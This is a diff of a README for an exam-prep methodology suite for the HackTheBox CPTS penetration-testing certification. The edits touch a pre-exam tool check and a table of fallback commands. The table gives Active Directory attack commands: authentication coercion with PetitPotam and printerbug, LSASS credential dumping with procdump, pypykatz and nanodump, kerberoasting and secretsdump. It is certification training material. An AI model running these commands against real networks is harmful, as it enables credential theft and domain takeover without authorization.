@@ -33,12 +33,15 @@ A comprehensive, exam-ready methodology suite for HackTheBox CPTS certification 
 > Do this **before** the exam clock starts.
 
 ```bash
+# 0. One-shot check of everything below: tools, versions, wordlists, disk, VPN
+bash automation/toolcheck.sh
+
 # 1. Tooling sanity — pin known-working versions
 nxc --version                              # NetExec ≥ 1.5.1 (CVE-2026-27884: spider_plus path traversal pre-1.5.1)
-certipy --version                          # Certipy v5.x (Python 3.12+)
-bloodhound-ce-python --version             # NOT bloodhound-python — CE schema differs
+certipy-ad -v                              # Certipy v5.x (Python 3.12+)
+which bloodhound-ce-python                 # NOT bloodhound-python — CE schema differs
 impacket-secretsdump 2>&1 | head -2 | tail -1   # Fortra impacket ≥ 0.13.0 (banner is on line 2 in some versions)
-which kerbrute coercer evil-winrm hashcat john ffuf feroxbuster nuclei sliver chisel ligolo-proxy
+which kerbrute coercer evil-winrm hashcat john ffuf feroxbuster nuclei sliver-client chisel ligolo-proxy
 reptor --version                           # SysReptor CLI for finding/PDF automation
 # If any missing → install BEFORE the clock starts. Exam-day installs eat hours.
 
@@ -115,6 +118,7 @@ If you just landed on a fresh target or subnet, follow this exact order:
 | [tunneling-pivoting.md](tunneling-pivoting.md) | SSH tunneling, Ligolo-ng, Chisel, socat, sshuttle, DNS tunneling, proxychains | When you need to reach internal networks through a pivot |
 | [password-cracking.md](password-cracking.md) | Hash identification, hashcat/john usage, wordlist prep, per-hash cracking strategies | When you capture hashes and need to crack them offline |
 | [file-transfers.md](file-transfers.md) | Download/upload methods for Linux and Windows, exfiltration techniques | When you need to transfer tools or data |
+| [kali-field-manual.md](kali-field-manual.md) | **Tool reference** — what every security tool on this Kali does, with examples. [HTML version](kali-field-manual.html) has search and fills in your IP/user/domain | When you know the phase but not the tool or its syntax |
 | [cheatsheet.md](cheatsheet.md) | **Single-page exam-day quick reference** — all critical commands in one file | During the exam — ctrl+F for any command |
 | [Reporting templates and structure](reporting/) | CherryTree structure, screenshot guide, report template | Before you start + when writing the report |
 | [mobile-and-thickclient-methodology.md](mobile-and-thickclient-methodology.md) | Mobile (APK/IPA) + thick-client (.NET/Java/Electron) — decompile, runtime intercept, shadow-API recon | When engagement scope includes a mobile app, Windows installer, or Java/.NET fat-client. NOT a CPTS topic. |
@@ -436,12 +440,12 @@ When the primary tool errors out, don't lose 30 minutes debugging — switch too
 
 | Primary | Common error | Fallback 1 | Fallback 2 |
 |---|---|---|---|
-| `bloodhound-ce-python -c All` | LDAP signing required / cert error | `bloodhound-ce-python --bloodhound-ce` (latest schema) | SharpHound CE on Windows host: `Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp` |
+| `bloodhound-ce-python -c All` | LDAP signing required / cert error | `rusthound-ce -d <DOMAIN> -u <USER>@<DOMAIN> -p <PASS> --ldaps -f <DC_FQDN> -i <DC_IP> -z` (default port 389 does a cleartext simple bind, which a DC that requires signing refuses — `--ldaps` + the DC FQDN for the TLS SAN is what actually gets past it) | SharpHound CE on Windows host: `Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp` |
 | `certipy-ad find` | impacket version mismatch | Pin `certipy-ad>=5.0` + `impacket>=0.13.0` | `Certify.exe find /vulnerable` from Windows |
 | `impacket-secretsdump` | `KRB_AP_ERR_SKEW` | sync clock: `sudo ntpdate <DC_IP>` or `sudo rdate -n <DC_IP>` | Use `nxc smb -k -H <HASH>` instead of impacket |
 | `impacket-getST` (S4U) | `KDC_ERR_BADOPTION` | Add `-force-forwardable` (Bronze Bit) | Try Rubeus `s4u` from Windows |
 | `nxc ldap --kerberoasting` | empty result | Try `impacket-GetUserSPNs <DOMAIN>/<USER>:<PASS> -dc-ip <DC_IP> -request` | Manual ldapsearch for `servicePrincipalName=*` |
-| `coercer coerce` | `STATUS_ACCESS_DENIED` on all methods | Try unauth path: `python3 PetitPotam.py <LISTENER> <DC_IP>` | If Spooler running: `python3 printerbug.py <DOMAIN>/<USER>:<PASS>@<DC_IP> <LISTENER>` |
+| `coercer coerce` | `STATUS_ACCESS_DENIED` on all methods | Try unauth path: `PetitPotam.py <LISTENER> <DC_IP>` | If Spooler running: `printerbug <DOMAIN>/<USER>:<PASS>@<DC_IP> <LISTENER>` |
 | `evil-winrm` | TLS cert error on cert auth | Add `-N` (skip TLS verify) or use HTTPS variant | `nxc winrm <TARGET> -u <USER> -p <PASS> -x 'cmd'` for one-shot exec |
 | `mimikatz sekurlsa::logonpasswords` | Credential Guard / RunAsPPL | `procdump -ma lsass.exe; pypykatz lsa minidump lsass.dmp` | `nanodump --pid <LSASS_PID>` (multi-method, more evasive) |
 | `hashcat` (no GPU on exam host) | slow CPU cracking | `john --format=<HASH_TYPE>` (CPU-tuned) | Online lookup: crackstation.net (only for already-leaked hashes) |
